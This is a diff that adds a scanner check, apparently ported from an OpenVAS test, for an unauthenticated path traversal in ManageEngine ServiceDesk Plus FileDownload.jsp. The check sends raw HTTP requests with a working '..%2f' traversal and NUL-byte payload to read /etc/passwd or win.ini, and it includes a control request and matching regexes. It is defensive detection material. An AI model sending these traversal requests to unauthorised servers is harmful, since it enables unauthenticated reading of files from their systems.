@@ -1,0 +1,117 @@
+# ManageEngine ServiceDesk Plus workorder/FileDownload.jsp fName path traversal (no CVE)
+#
+# FileDownload.jsp streams the file named by the fName parameter from the support
+# attachments directory without removing "../" sequences; a NUL byte (%00) ends the
+# name. The slashes are sent as %2f exactly as the product's scanners do, so the
+# request goes out verbatim over a raw socket (an HTTP client would normalise it).
+#
+# Detection (read-only, QoD 75): seven "..%2f" followed by etc%2fpasswd%00 must return
+# a root passwd line; windows%2fwin.ini%00 must return a win.ini section header.
+# Control: the same traversal to a random absent file must return neither, so a server
+# that answers every request with the same file is not reported. No file content is
+# copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_manage_engine_servicedesk_plus_path_traversal_vuln_oct15.nasl
+# (GPL-2.0-only). The NASL probes only the detected install directory; the web root is used
+# here.
+uid: 029b857e-4817-4259-acf5-e44f6657ccc2
+name: "ManageEngine ServiceDesk Plus FileDownload.jsp fName Path Traversal"
+description: |
+  Tests ManageEngine ServiceDesk Plus for the path traversal in the fName parameter of
+  workorder/FileDownload.jsp. The feed requests the page with seven "..%2f" sequences followed by
+  etc%2fpasswd (or windows%2fwin.ini) and a NUL byte, sent verbatim over a raw socket, and reports
+  the server when a root entry of the passwd file or a win.ini section header comes back. A
+  request for a random absent file with the same traversal must return neither, so a server that
+  serves the same content for every request is not reported. Only world-readable system files are
+  requested and no file content is put in the finding.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [manageengine, servicedesk-plus, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.manageengine.com/products/service-desk/"
+  # OpenVAS/Greenbone NASL 2015/gb_manage_engine_servicedesk_plus_path_traversal_vuln_oct15.nasl (GPL-2.0-only)
+
+steps:
+  - id: mint
+    action: script
+    code: '#{ rnd: "noctis" + rand_hex(6) }'
+    store_as: g
+
+  - id: init-proof
+    action: set_var
+    var_name: proof
+    var_value: ""
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {banner: ""}
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {banner: ""}
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /workorder/FileDownload.jsp?module=support&fName=..%2f..%2f..%2f..%2f..%2f..%2f..%2f{{g.rnd}}%2fpasswd%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /workorder/FileDownload.jsp?module=support&fName=..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: pw
+
+  - id: read-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /workorder/FileDownload.jsp?module=support&fName=..%2f..%2f..%2f..%2f..%2f..%2f..%2fwindows%2fwin.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: wi
+
+  - id: verdict
+    action: script
+    condition: 'type_of(ctl.banner) == "string" && ctl.banner != ""'
+    code: |
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let pat_p = "root:[^:\\r\\n]*:0:[01]:";
+      let pat_w = "(?i)\\[(font|extension|file)s\\]";
+      let ctl_hit = type_of(eregmatch(pat_p, c)) == "array" && eregmatch(pat_p, c).len() > 0
+        || type_of(eregmatch(pat_w, c)) == "array" && eregmatch(pat_w, c).len() > 0;
+      let pm = eregmatch(pat_p, p);
+      let wm = eregmatch(pat_w, w);
+      if ctl_hit { "" }
+      else if type_of(pm) == "array" && pm.len() > 0 { "passwd" }
+      else if type_of(wm) == "array" && wm.len() > 0 { "win.ini" }
+      else { "" }
+    store_as: proof
+
+  - id: report
+    action: match
+    source: proof
+    pattern: "^(passwd|win\\.ini)$"
+    on_match:
+      finding:
+        title: "ManageEngine ServiceDesk Plus FileDownload.jsp Path Traversal"
+        description: "workorder/FileDownload.jsp returned the content of a system file for a fName value made of ..%2f sequences, while the same traversal to an absent file returned none. Any readable file of the server can be downloaded without authentication."
+        remediation: "Update ServiceDesk Plus to a release that validates the fName parameter, and restrict access to the web interface to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /workorder/FileDownload.jsp with fName traversal to {{proof}} returned the file content (content not shown); an absent file did not"
+      stop: true
